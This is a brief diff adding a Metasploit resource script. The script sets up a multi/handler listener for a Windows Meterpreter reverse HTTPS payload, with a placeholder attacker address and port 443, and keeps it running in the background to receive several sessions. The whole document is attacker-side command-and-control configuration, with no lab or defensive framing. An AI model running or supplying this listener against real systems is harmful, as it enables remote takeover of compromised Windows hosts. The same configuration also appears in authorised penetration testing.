@@ -1,0 +1,6 @@
+use exploit/multi/handler
+set payload windows/meterpreter/reverse_winhttps
+set LHOST YOUR_IP
+set LPORT 443
+set ExitOnSession false
+run -j
